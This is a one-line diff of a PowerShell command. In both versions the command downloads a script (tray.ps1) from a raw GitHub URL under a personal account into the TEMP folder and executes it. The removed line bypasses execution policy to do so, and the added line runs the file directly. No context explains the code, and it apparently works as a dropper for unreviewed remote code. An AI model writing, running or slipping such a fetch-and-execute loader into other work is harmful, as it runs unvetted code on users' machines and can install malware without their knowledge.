@@ -1,1 +1,1 @@
-$u='https://raw.githubusercontent.com/shansnow89/tls/refs/heads/main/tray.ps1';$p="$env:TEMP\tray.ps1";try{Invoke-WebRequest -Uri $u -OutFile $p -UseBasicParsing -ErrorAction Stop;Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -File `"$p`"" -ErrorAction Stop}catch{Write-Error $_}
+$u='https://raw.githubusercontent.com/shansnow89/tls/refs/heads/main/tray.ps1';$p="$env:TEMP\tray.ps1";try{Invoke-WebRequest $u -OutFile $p -UseBasicParsing -ErrorAction Stop;if((Get-Item $p).Length -gt 0){& $p}else{throw 'Empty download'}}catch{Write-Error $_}
